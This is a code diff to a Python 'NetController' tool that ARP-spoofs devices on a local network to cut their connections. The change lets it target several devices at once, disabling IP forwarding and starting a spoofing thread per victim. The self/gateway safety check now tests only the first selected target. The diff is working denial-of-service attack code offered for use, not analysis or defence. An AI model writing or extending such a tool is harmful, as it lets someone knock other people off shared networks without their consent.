@@ -450,42 +450,55 @@ class NetController:
             print(f"{i:<3} {device['ip']:<15} {device['mac']:<18} {device['vendor']} {label}")
 
         try:
-            choice = input(f"\n{Fore.CYAN}Enter device index to toggle (e.g., 2) or 'q' to quit: ")
-            if choice.lower() == 'q':
+            choices = input(f"\n{Fore.CYAN}Enter device indices to toggle (comma-separated, e.g., 2,3) or 'q' to quit: ")
+            if choices.lower() == 'q':
                 return
             
-            idx = int(choice)
-            target = devices[idx]
+            selected_indices = [int(x.strip()) for x in choices.split(',') if x.strip().isdigit()]
+            targets = [devices[i] for i in selected_indices if i < len(devices)]
             
-            if target['ip'] == self.gateway_ip or target['ip'] == self.local_ip:
+            if not targets:
+                print(f"{Fore.RED}[!] No valid targets selected.")
+                return
+            
+            if targets[0]['ip'] == self.gateway_ip or targets[0]['ip'] == self.local_ip:
                 print(f"{Fore.RED}[!] Cannot target yourself or the gateway.")
                 return
 
-            self.targets.append(target['ip'])
-            print(f"{Fore.RED}[!] Cutting connection for {target['ip']}...")
+            self.targets = [t['ip'] for t in targets]
             
             # Disable IP forwarding to force "Cut"
             self.toggle_ip_forwarding(enable=False)
 
-            # Start spoofing thread
-            t = threading.Thread(target=self.spoof, args=(target['ip'], target['mac'], self.gateway_ip, gateway_mac))
-            t.daemon = True
-            t.start()
+            # Start spoofing threads for all selected targets
+            for target in targets:
+                t = threading.Thread(target=self.spoof, args=(target['ip'], target['mac'], self.gateway_ip, gateway_mac))
+                t.daemon = True
+                t.start()
+                print(f"{Fore.RED}[!] Cutting connection for {target['ip']}...")
 
-            print(f"{Fore.YELLOW}[*] Monitoring... Press Ctrl+C to stop and restore.")
-            while True:
+            print(f"{Fore.YELLOW}[*] Monitoring... Press Ctrl+C to stop and restore all.")
+            while self.is_running:
                 time.sleep(1)
 
         except KeyboardInterrupt:
             self.is_running = False
-            print(f"\n{Fore.BLUE}[*] Shutting down...")
-            if self.targets:
-                self.restore(target['ip'], target['mac'], self.gateway_ip, gateway_mac)
+            print(f"\n{Fore.BLUE}[*] Shutting down and restoring all targets...")
+            for ip in self.targets:
+                target = None
+                for t in devices:
+                    if t['ip'] == ip:
+                        target = t
+                        break
+                if target:
+                    self.restore(target['ip'], target['mac'], self.gateway_ip, gateway_mac)
+            self.targets = []
             # Re-enable IP forwarding to be nice to the system
             self.toggle_ip_forwarding(enable=True)
             print(f"{Fore.GREEN}[+] All systems restored. Goodbye!")
         except Exception as e:
             print(f"{Fore.RED}[!] Error: {e}")
+            self.is_running = False
 
 if __name__ == "__main__":
     if os.getuid() != 0:
